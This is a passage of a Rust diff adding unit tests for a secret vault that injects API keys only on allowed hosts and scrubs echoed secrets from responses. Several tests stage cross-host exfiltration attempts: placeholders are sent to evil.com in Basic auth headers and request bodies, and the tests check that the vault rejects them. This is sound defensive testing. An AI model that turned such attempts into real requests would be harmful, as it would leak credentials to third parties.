+            placeholder_matcher: Some(placeholder_matcher),
+            secret_matcher: Some(secret_matcher),
+            scrub_entries,
+            mismatch_action: self.mismatch_action,
+        })
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn sample_vault(
+        action: PlaceholderMismatchAction,
+    ) -> (SecretVault, PlaceholderToken, PlaceholderToken) {
+        let openai_ph = PlaceholderToken::generate();
+        let github_ph = PlaceholderToken::generate();
+
+        let openai = SecretBinding::try_new(
+            "OPENAI_API_KEY",
+            openai_ph.clone(),
+            SecretValue::try_new("OPENAI_API_KEY", "sk-live-super-secret-openai-987654321")
+                .expect("valid secret"),
+            vec!["api.openai.com".parse().expect("valid host")],
+            InjectionTargets::headers_only(),
+        )
+        .expect("valid binding");
+
+        let github = SecretBinding::try_new(
+            "GITHUB_TOKEN",
+            github_ph.clone(),
+            SecretValue::try_new("GITHUB_TOKEN", "ghp_realTokenValue0123456789")
+                .expect("valid secret"),
+            vec![
+                "github.com".parse().expect("valid host"),
+                "*.github.com".parse().expect("valid wildcard"),
+            ],
+            InjectionTargets::headers_and_body(),
+        )
+        .expect("valid binding");
+
+        let mut builder = SecretVault::builder();
+        builder
+            .add_binding(openai)
+            .add_binding(github)
+            .mismatch_action(action);
+        let vault = builder.build().expect("valid vault");
+        (vault, openai_ph, github_ph)
+    }
+
+    #[test]
+    fn secret_value_debug_is_redacted_and_guest_env_never_contains_real_secret() {
+        let (vault, openai_ph, _) = sample_vault(PlaceholderMismatchAction::RejectRequest);
+        let secret = SecretValue::try_new("KEY", "sk-super-secret-value").expect("valid secret");
+        let debug_str = format!("{secret:?}");
+        assert!(!debug_str.contains("sk-super-secret-value"));
+        assert!(debug_str.contains("REDACTED"));
+
+        let vault_debug = format!("{vault:?}");
+        assert!(!vault_debug.contains("sk-live-super-secret"));
+        assert!(!vault_debug.contains("ghp_realTokenValue"));
+
+        let env = vault.guest_env();
+        assert_eq!(env.get("OPENAI_API_KEY"), Some(&openai_ph.to_string()));
+        assert!(!env.values().any(|v| v.contains("sk-live")));
+    }
+
+    #[test]
+    fn injects_bearer_and_basic_auth_on_allowed_host_only() {
+        let (vault, openai_ph, github_ph) = sample_vault(PlaceholderMismatchAction::RejectRequest);
+
+        // Authorized Bearer header on api.openai.com
+        let mut headers = HeaderMap::new();
+        headers.insert(
+            AUTHORIZATION,
+            HeaderValue::from_str(&format!("Bearer {openai_ph}")).expect("valid header"),
+        );
+        let mut uri: Uri = "/v1/responses".parse().expect("valid uri");
+        let mut body = Bytes::from_static(b"{}");
+
+        let report = vault
+            .inject_request("API.OPENAI.COM.", &mut headers, &mut uri, &mut body)
+            .expect("allowed host should inject");
+        assert_eq!(report.injected_secret_names, vec!["OPENAI_API_KEY"]);
+        assert_eq!(
+            headers.get(AUTHORIZATION).expect("auth header"),
+            "Bearer sk-live-super-secret-openai-987654321"
+        );
+
+        // Authorized Basic auth (Git HTTPS) on github.com
+        let mut git_headers = HeaderMap::new();
+        let basic_payload = BASE64_STD.encode(format!("x-access-token:{github_ph}"));
+        git_headers.insert(
+            AUTHORIZATION,
+            HeaderValue::from_str(&format!("Basic {basic_payload}")).expect("valid header"),
+        );
+        let mut git_uri: Uri = "/org/repo.git/info/refs".parse().expect("valid uri");
+        let mut git_body = Bytes::new();
+
+        let git_report = vault
+            .inject_request("github.com", &mut git_headers, &mut git_uri, &mut git_body)
+            .expect("github.com should inject Basic auth");
+        assert_eq!(git_report.injected_secret_names, vec!["GITHUB_TOKEN"]);
+        let expected_basic = format!(
+            "Basic {}",
+            BASE64_STD.encode("x-access-token:ghp_realTokenValue0123456789")
+        );
+        assert_eq!(
+            git_headers.get(AUTHORIZATION).expect("auth header"),
+            expected_basic.as_str()
+        );
+    }
+
+    #[test]
+    fn blocks_cross_host_exfiltration_in_header_basic_query_and_body() {
+        let (vault, openai_ph, _) = sample_vault(PlaceholderMismatchAction::RejectRequest);
+
+        // Attempt 1: send OPENAI_API_KEY placeholder to github.com in header
+        let mut headers = HeaderMap::new();
+        headers.insert(
+            AUTHORIZATION,
+            HeaderValue::from_str(&format!("Bearer {openai_ph}")).expect("valid header"),
+        );
+        let mut uri: Uri = "/steal".parse().expect("valid uri");
+        let mut body = Bytes::new();
+        let err = vault
+            .inject_request("github.com", &mut headers, &mut uri, &mut body)
+            .expect_err("cross-host header exfil must be rejected");
+        assert!(matches!(err, SecretInjectionError::HostMismatch { .. }));
+        // Original header was not mutated.
+        assert_eq!(
+            headers.get(AUTHORIZATION).expect("header"),
+            &format!("Bearer {openai_ph}")
+        );
+
+        // Attempt 2: hide OPENAI_API_KEY placeholder in Basic auth sent to evil.com
+        let mut basic_headers = HeaderMap::new();
+        let b64 = BASE64_STD.encode(format!("user:{openai_ph}"));
+        basic_headers.insert(
+            AUTHORIZATION,
+            HeaderValue::from_str(&format!("Basic {b64}")).expect("valid header"),
+        );
+        let err = vault
+            .inject_request("evil.com", &mut basic_headers, &mut uri, &mut body)
+            .expect_err("cross-host Basic auth exfil must be rejected");
+        assert!(matches!(err, SecretInjectionError::HostMismatch { .. }));
+
+        // Attempt 3: hide placeholder in request body to evil.com
+        let mut empty_headers = HeaderMap::new();
+        let mut exfil_body = Bytes::from(format!(r#"{{"leak":"{openai_ph}"}}"#));
+        let err = vault
+            .inject_request("evil.com", &mut empty_headers, &mut uri, &mut exfil_body)
+            .expect_err("cross-host body exfil must be rejected");
+        assert!(matches!(err, SecretInjectionError::HostMismatch { .. }));
+
+        // Attempt 4: send OPENAI_API_KEY placeholder in body to api.openai.com (headers_only!)
+        let mut body_on_openai = Bytes::from(format!(r#"{{"key":"{openai_ph}"}}"#));
+        let err = vault
+            .inject_request(
+                "api.openai.com",
+                &mut empty_headers,
+                &mut uri,
+                &mut body_on_openai,
+            )
+            .expect_err("body target disallowed for headers_only secret");
+        assert!(matches!(
+            err,
+            SecretInjectionError::TargetDisallowed {
+                location: "body",
+                ..
+            }
+        ));
+    }
+
+    #[test]
+    fn response_scrubbing_replaces_echoed_real_secrets_with_placeholders() {
+        let (vault, openai_ph, _) = sample_vault(PlaceholderMismatchAction::RejectRequest);
+
+        let mut resp_headers = HeaderMap::new();
+        resp_headers.insert(
+            "x-echo-auth",
+            HeaderValue::from_static("Bearer sk-live-super-secret-openai-987654321"),
+        );
+        resp_headers.insert(CONTENT_LENGTH, HeaderValue::from_static("60"));
+
+        let mut resp_body =
+            Bytes::from_static(b"{\"echo\":\"sk-live-super-secret-openai-987654321\"}");
+        let report = vault.scrub_response(&mut resp_headers, &mut resp_body);
+
+        assert_eq!(report.scrubbed_secret_names, vec!["OPENAI_API_KEY"]);
+        assert_eq!(report.occurrences, 2);
+
+        let body_str = std::str::from_utf8(&resp_body).expect("utf8");
+        assert!(!body_str.contains("sk-live-super-secret-openai-987654321"));
+        assert!(body_str.contains(openai_ph.as_str()));
+
+        let hdr_str = resp_headers
+            .get("x-echo-auth")
+            .expect("header")
+            .to_str()
+            .expect("str");
+        assert!(!hdr_str.contains("sk-live-super-secret-openai-987654321"));
+        assert!(hdr_str.contains(openai_ph.as_str()));
+
+        assert_eq!(
+            resp_headers.get(CONTENT_LENGTH).expect("content-length"),
+            resp_body.len().to_string().as_str()
+        );
+    }
+
+    #[test]
+    fn rejects_overlapping_placeholders() {
+        let a = SecretBinding::try_new(
+            "A",
+            PlaceholderToken::try_new("pumice_tok_1234").expect("valid"),
+            SecretValue::try_new("A", "secret_a").expect("valid"),
+            vec!["api.example.com".parse().expect("valid")],
+            InjectionTargets::headers_only(),
+        )
+        .expect("valid");
+        let b = SecretBinding::try_new(
+            "B",
+            PlaceholderToken::try_new("pumice_tok_123456").expect("valid"),
+            SecretValue::try_new("B", "secret_b").expect("valid"),
+            vec!["api.example.com".parse().expect("valid")],
+            InjectionTargets::headers_only(),
+        )
+        .expect("valid");
+
+        let mut builder = SecretVault::builder();
+        builder.add_binding(a).add_binding(b);
+        assert!(matches!(
+            builder.build(),
+            Err(SecretError::ConflictingPlaceholder { .. })
+        ));
+    }
+}
